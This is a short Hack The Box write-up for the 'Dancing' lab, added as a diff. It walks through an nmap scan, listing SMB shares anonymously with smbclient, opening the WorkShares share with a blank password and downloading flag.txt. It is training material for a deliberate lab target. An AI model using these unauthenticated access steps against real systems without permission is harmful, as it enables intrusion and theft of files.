@@ -1,0 +1,86 @@
+Hack The Box – Dancing
+
+Difficulty: Very Easy
+OS: Windows
+Category: SMB Enumeration
+
+1. Reconnaissance
+
+Scan the target using Nmap:
+
+bash
+nmap -sC -sV 10.129.153.107
+
+
+Finding: Port 445 (SMB) is open.
+
+2. SMB Enumeration
+
+List available SMB shares:
+
+bash
+smbclient -L //10.129.153.107 -N
+
+
+Discovered shares:
+
+ADMIN$
+C$
+IPC$
+WorkShares
+3. Access SMB Share
+
+Connect to the accessible share using a blank password:
+
+bash
+smbclient //10.129.153.107/WorkShares -N
+
+4. Enumerate Directories
+
+List the available directories:
+
+bash
+ls
+
+
+Found:
+
+Amy.J
+James.P
+
+Explore James.P:
+
+bash
+cd James.P
+ls
+
+
+Found flag.txt.
+
+5. Download the Flag
+
+Download the file:
+
+bash
+get flag.txt
+
+
+Exit SMB:
+
+bash
+exit
+
+
+Read the downloaded flag:
+
+bash
+cat flag.txt
+
+6. Key Takeaways
+SMB uses TCP port 445.
+smbclient -L lists available shares.
+-N attempts access without a password.
+ls lists files and directories.
+get downloads files from SMB shares.
+
+Result: Successfully accessed the WorkShares SMB share using a blank password and retrieved the flag.
